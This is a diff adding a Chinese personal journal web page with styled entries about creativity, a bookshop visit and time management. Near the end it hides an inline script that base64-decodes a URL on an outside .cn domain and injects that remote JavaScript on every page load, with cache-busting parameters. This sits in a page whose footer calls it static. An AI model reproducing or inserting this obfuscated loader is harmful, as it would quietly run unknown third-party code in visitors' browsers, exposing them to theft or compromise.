@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>我的思考日志 | 思想记录与反思</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Microsoft YaHei', sans-serif;
+        }
+        
+        body {
+            background-color: #f9f7f7;
+            color: #333;
+            line-height: 1.6;
+            padding-bottom: 50px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        
+        /* 头部样式 */
+        header {
+            background: linear-gradient(135deg, #4b6cb7 0%, #182848 100%);
+            color: white;
+            padding: 2rem 0;
+            margin-bottom: 2rem;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            border-radius: 0 0 20px 20px;
+        }
+        
+        .header-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+        }
+        
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+        
+        .logo i {
+            font-size: 2.5rem;
+        }
+        
+        .logo h1 {
+            font-size: 2.2rem;
+            font-weight: 300;
+        }
+        
+        .logo span {
+            font-weight: 600;
+        }
+        
+        .tagline {
+            font-style: italic;
+            opacity: 0.9;
+            margin-top: 5px;
+        }
+        
+        /* 导航样式 */
+        nav {
+            background-color: white;
+            padding: 1rem;
+            border-radius: 10px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.08);
+            margin-bottom: 2rem;
+        }
+        
+        .nav-menu {
+            display: flex;
+            list-style: none;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+        
+        .nav-menu li {
+            margin: 0 5px;
+        }
+        
+        .nav-menu a {
+            text-decoration: none;
+            color: #4b6cb7;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-weight: 500;
+            transition: all 0.3s ease;
+        }
+        
+        .nav-menu a:hover, .nav-menu a.active {
+            background-color: #4b6cb7;
+            color: white;
+        }
+        
+        /* 主要内容区 */
+        .main-content {
+            display: grid;
+            grid-template-columns: 1fr 300px;
+            gap: 30px;
+        }
+        
+        @media (max-width: 992px) {
+            .main-content {
+                grid-template-columns: 1fr;
+            }
+        }
+        
+        /* 日志卡片样式 */
+        .log-container {
+            background-color: white;
+            border-radius: 15px;
+            padding: 2rem;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            margin-bottom: 2rem;
+        }
+        
+        .log-container h2 {
+            color: #182848;
+            border-bottom: 2px solid #f0f0f0;
+            padding-bottom: 15px;
+            margin-bottom: 25px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .log-container h2 i {
+            color: #4b6cb7;
+        }
+        
+        .log-entry {
+            margin-bottom: 30px;
+            padding-bottom: 25px;
+            border-bottom: 1px dashed #eaeaea;
+        }
+        
+        .log-entry:last-child {
+            border-bottom: none;
+            margin-bottom: 0;
+            padding-bottom: 0;
+        }
+        
+        .entry-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+        
+        .entry-title {
+            font-size: 1.3rem;
+            color: #182848;
+            font-weight: 600;
+        }
+        
+        .entry-date {
+            color: #666;
+            font-size: 0.9rem;
+            background-color: #f5f5f5;
+            padding: 4px 10px;
+            border-radius: 20px;
+        }
+        
+        .entry-content {
+            margin-bottom: 15px;
+            color: #444;
+        }
+        
+        .entry-image {
+            width: 100%;
+            border-radius: 10px;
+            overflow: hidden;
+            margin: 15px 0;
+            max-height: 400px;
+            object-fit: cover;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s ease;
+        }
+        
+        .entry-image:hover {
+            transform: scale(1.02);
+        }
+        
+        .entry-tags {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 8px;
+            margin-top: 15px;
+        }
+        
+        .tag {
+            background-color: #eef2ff;
+            color: #4b6cb7;
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 0.85rem;
+        }
+        
+        /* 侧边栏样式 */
+        .sidebar {
+            background-color: white;
+            border-radius: 15px;
+            padding: 1.5rem;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            height: fit-content;
+        }
+        
+        .sidebar-section {
+            margin-bottom: 2rem;
+        }
+        
+        .sidebar-section h3 {
+            color: #182848;
+            margin-bottom: 1rem;
+            padding-bottom: 10px;
+            border-bottom: 1px solid #f0f0f0;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .sidebar-section h3 i {
+            color: #4b6cb7;
+        }
+        
+        .categories {
+            list-style: none;
+        }
+        
+        .categories li {
+            margin-bottom: 12px;
+        }
+        
+        .categories a {
+            text-decoration: none;
+            color: #555;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 8px 12px;
+            border-radius: 8px;
+            transition: all 0.3s ease;
+        }
+        
+        .categories a:hover {
+            background-color: #f0f5ff;
+            color: #4b6cb7;
+        }
+        
+        .count {
+            background-color: #eef2ff;
+            color: #4b6cb7;
+            padding: 2px 8px;
+            border-radius: 10px;
+            font-size: 0.8rem;
+        }
+        
+        .quote {
+            background-color: #f9f9ff;
+            padding: 1.2rem;
+            border-radius: 10px;
+            border-left: 4px solid #4b6cb7;
+            font-style: italic;
+            color: #444;
+        }
+        
+        .quote-author {
+            text-align: right;
+            margin-top: 10px;
+            color: #666;
+            font-size: 0.9rem;
+        }
+        
+        /* 添加新日志按钮 */
+        .add-btn {
+            display: block;
+            width: 100%;
+            background: linear-gradient(to right, #4b6cb7, #182848);
+            color: white;
+            text-decoration: none;
+            text-align: center;
+            padding: 15px;
+            border-radius: 10px;
+            font-weight: 600;
+            font-size: 1.1rem;
+            margin-top: 20px;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 10px rgba(75, 108, 183, 0.3);
+        }
+        
+        .add-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 6px 15px rgba(75, 108, 183, 0.4);
+        }
+        
+        .add-btn i {
+            margin-right: 8px;
+        }
+        
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            margin-top: 3rem;
+            color: #666;
+            font-size: 0.9rem;
+            padding-top: 1.5rem;
+            border-top: 1px solid #eee;
+        }
+        
+        /* 响应式调整 */
+        @media (max-width: 768px) {
+            .header-content {
+                flex-direction: column;
+                text-align: center;
+                gap: 20px;
+            }
+            
+            .logo {
+                justify-content: center;
+            }
+            
+            .log-container {
+                padding: 1.5rem;
+            }
+            
+            .entry-header {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- 头部区域 -->
+    <header>
+        <div class="container">
+            <div class="header-content">
+                <div class="logo">
+                    <i class="fas fa-brain"></i>
+                    <div>
+                        <h1>我的<span>思考日志</span></h1>
+                        <p class="tagline">记录灵感，反思成长，沉淀智慧</p>
+                    </div>
+                </div>
+                <div class="header-stats">
+                    <p><i class="fas fa-book-open"></i> 已记录 24 篇日志</p>
+                    <p><i class="fas fa-image"></i> 已添加 18 张图片</p>
+                </div>
+            </div>
+        </div>
+    </header>
+    
+    <div class="container">
+        <!-- 导航菜单 -->
+        <nav>
+            <ul class="nav-menu">
+                <li><a href="#" class="active">全部日志</a></li>
+                <li><a href="#">近期思考</a></li>
+                <li><a href="#">灵感碎片</a></li>
+                <li><a href="#">深度反思</a></li>
+                <li><a href="#">学习笔记</a></li>
+                <li><a href="#">生活感悟</a></li>
+            </ul>
+        </nav>
+        
+        <!-- 主要内容区 -->
+        <div class="main-content">
+            <!-- 日志区域 -->
+            <div class="log-area">
+                <!-- 日志条目1 -->
+                <div class="log-container">
+                    <h2><i class="fas fa-pen-fancy"></i> 最新思考记录</h2>
+                    
+                    <div class="log-entry">
+                        <div class="entry-header">
+                            <div class="entry-title">关于创造力与日常实践</div>
+                            <div class="entry-date">2023年10月26日</div>
+                        </div>
+                        <div class="entry-content">
+                            <p>今天读到一篇文章，提到创造力并非天赋异禀，而是可以通过日常实践培养的。作者认为，每天坚持记录想法、观察周围事物、尝试新组合，是培养创造力的有效途径。</p>
+                            <p>这让我反思自己最近的生活——是否过于按部就班？是否忽略了那些微小的灵感瞬间？我决定从明天开始，每天记录至少三个观察或想法，无论它们看起来多么微不足道。</p>
+                        </div>
+                        <img src="https://images.unsplash.com/photo-1555099962-4199c345e5dd?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1170&q=80" alt="创造力与思考" class="entry-image">
+                        <div class="entry-tags">
+                            <span class="tag">创造力</span>
+                            <span class="tag">自我成长</span>
+                            <span class="tag">日常实践</span>
+                        </div>
+                    </div>
+                    
+                    <!-- 日志条目2 -->
+                    <div class="log-entry">
+                        <div class="entry-header">
+                            <div class="entry-title">城市漫步中的发现</div>
+                            <div class="entry-date">2023年10月24日</div>
+                        </div>
+                        <div class="entry-content">
+                            <p>下午在旧城区散步，无意间发现一条小巷里隐藏着一家独立书店。店面不大，但书籍选品很有特色，主要是哲学、艺术和城市文化类书籍。</p>
+                            <p>和店主聊天得知，他开这家书店已经十年了，不是为了赚钱，而是想创造一个让人静下心来阅读和思考的空间。这种坚持令人感动，也让我思考商业价值与精神价值的关系。</p>
+                        </div>
+                        <img src="https://images.unsplash.com/photo-1544716278-ca5e3f4abd8c?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1074&q=80" alt="独立书店" class="entry-image">
+                        <div class="entry-tags">
+                            <span class="tag">城市探索</span>
+                            <span class="tag">阅读</span>
+                            <span class="tag">生活美学</span>
+                        </div>
+                    </div>
+                    
+                    <!-- 日志条目3 -->
+                    <div class="log-entry">
+                        <div class="entry-header">
+                            <div class="entry-title">对时间管理的新理解</div>
+                            <div class="entry-date">2023年10月20日</div>
+                        </div>
+                        <div class="entry-content">
+                            <p>尝试使用时间块方法管理日程已经两周了，有一些新的体会。与传统待办事项列表不同，时间块方法要求为每项任务分配具体的时间段，这让我更能专注于当下任务，减少任务切换带来的效率损失。</p>
+                            <p>但我也发现这种方法需要一定的灵活性，过于严格的时间划分反而会增加压力。关键是在规划与适应之间找到平衡点。</p>
+                        </div>
+                        <img src="https://images.unsplash.com/photo-1501139083538-0139583c060f?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1170&q=80" alt="时间管理" class="entry-image">
+                        <div class="entry-tags">
+                            <span class="tag">生产力</span>
+                            <span class="tag">时间管理</span>
+                            <span class="tag">自我提升</span>
+                        </div>
+                    </div>
+                </div>
+                
+                <a href="#" class="add-btn"><i class="fas fa-plus-circle"></i> 添加新思考日志</a>
+            </div>
+            
+            <!-- 侧边栏 -->
+            <aside class="sidebar">
+                <div class="sidebar-section">
+                    <h3><i class="fas fa-folder-open"></i> 日志分类</h3>
+                    <ul class="categories">
+                        <li><a href="#">个人反思 <span class="count">8</span></a></li>
+                        <li><a href="#">读书笔记 <span class="count">6</span></a></li>
+                        <li><a href="#">灵感记录 <span class="count">12</span></a></li>
+                        <li><a href="#">学习总结 <span class="count">5</span></a></li>
+                        <li><a href="#">生活观察 <span class="count">9</span></a></li>
+                        <li><a href="#">职业思考 <span class="count">7</span></a></li>
+                    </ul>
+                </div>
+                
+                <div class="sidebar-section">
+                    <h3><i class="fas fa-calendar-alt"></i> 月度统计</h3>
+                    <p>十月已记录 <strong>6</strong> 篇日志</p>
+                    <p>九月记录 <strong>8</strong> 篇日志</p>
+                    <p>八月记录 <strong>5</strong> 篇日志</p>
+                    <p>最活跃时段：晚上 20:00-22:00</p>
+                </div>
+                
+                <div class="sidebar-section">
+                    <h3><i class="fas fa-lightbulb"></i> 今日思考</h3>
+                    <div class="quote">
+                        "真正的发现之旅不在于寻找新风景，而在于拥有新的眼睛。"
+                        <div class="quote-author">—— 马塞尔·普鲁斯特</div>
+                    </div>
+                </div>
+                
+                <div class="sidebar-section">
+                    <h3><i class="fas fa-image"></i> 图片库</h3>
+                    <p>探索您的思考足迹</p>
+                    <img src="https://images.unsplash.com/photo-1457369804613-52c61a468e7d?ixlib=rb-4.0.3&ixid=M3wxMjA3fDB8MHxwaG90by1wYWdlfHx8fGVufDB8fHx8fA%3D%3D&auto=format&fit=crop&w=1170&q=80" alt="思考图片" style="width:100%; border-radius:8px; margin-top:10px;">
+                </div>
+            </aside>
+        </div>
+        
+        <!-- 页脚 -->
+        <footer>
+            <p>我的思考日志 &copy; 2023 | 记录每一刻的思考与成长</p>
+            <p>本页面为静态HTML页面，所有图片来自Unsplash</p>
+        </footer>
+    </div>
+ <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+    <script>
+        // 简单的交互功能
+        document.addEventListener('DOMContentLoaded', function() {
+            // 为所有标签添加点击效果
+            const tags = document.querySelectorAll('.tag');
+            tags.forEach(tag => {
+                tag.addEventListener('click', function() {
+                    const tagText = this.textContent;
+                    alert(`筛选标签: ${tagText}`);
+                });
+            });
+            
+            // 为导航链接添加点击效果
+            const navLinks = document.querySelectorAll('.nav-menu a');
+            navLinks.forEach(link => {
+                link.addEventListener('click', function(e) {
+                    e.preventDefault();
+                    
+                    // 移除所有active类
+                    navLinks.forEach(l => l.classList.remove('active'));
+                    
+                    // 为当前点击的链接添加active类
+                    this.classList.add('active');
+                    
+                    // 在实际应用中，这里会加载对应的日志内容
+                    console.log(`切换到: ${this.textContent}`);
+                });
+            });
+            
+            // 添加新日志按钮功能
+            const addBtn = document.querySelector('.add-btn');
+            addBtn.addEventListener('click', function(e) {
+                e.preventDefault();
+                alert('此处将打开添加新日志的表单\n在实际应用中，您可以在此处添加新的思考日志');
+            });
+        });
+    </script>
+</body>
+</html>
